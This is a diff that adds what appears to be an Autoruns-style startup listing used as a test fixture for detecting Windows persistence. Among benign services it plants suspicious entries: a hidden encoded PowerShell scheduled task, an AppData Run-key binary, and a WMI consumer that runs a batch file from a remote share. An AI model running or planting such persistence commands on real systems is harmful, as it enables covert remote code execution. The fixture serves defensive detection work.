@@ -1,0 +1,8 @@
+Time	Entry Location	Entry	Enabled	Category	Profile	Description	Company	Image Path	Version	Launch String
+20240101-000000	HKLM\SYSTEM\CurrentControlSet\Services	WinDefend	enabled	Services	System-wide	Microsoft Defender Antivirus Service	Microsoft Corporation	c:\programdata\microsoft\windows defender\platform\4.18\msmpeng.exe	4.18	"C:\ProgramData\Microsoft\Windows Defender\platform\4.18\MsMpEng.exe"
+20240101-000000	HKCU\Software\Microsoft\Windows\CurrentVersion\Run	Updater	enabled	Logon	HOST\alice			c:\users\alice\appdata\roaming\upd\upd.exe		"C:\Users\alice\AppData\Roaming\upd\upd.exe" -silent
+20240101-000000	Task Scheduler	\Maintenance\Sync	enabled	Scheduled Tasks	System-wide			c:\windows\system32\windowspowershell\v1.0\powershell.exe	10.0	powershell.exe -nop -w hidden -enc SQBFAFgA
+20240101-000000	HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run	OldTool	disabled	Logon	System-wide	Old tool	Vendor Inc	File not found: C:\Program Files\Old\old.exe		C:\Program Files\Old\old.exe
+20240101-000000	HKLM\System\CurrentControlSet\Services	Spooler	enabled	Services	System-wide	Print Spooler	Microsoft Corporation	c:\windows\system32\spoolsv.exe	10.0	%SystemRoot%\System32\spoolsv.exe
+20240101-000000	WMI	ConsumerX	enabled	WMI	System-wide					cmd.exe /c \\203.0.113.5\share\x.bat
+truncated	line
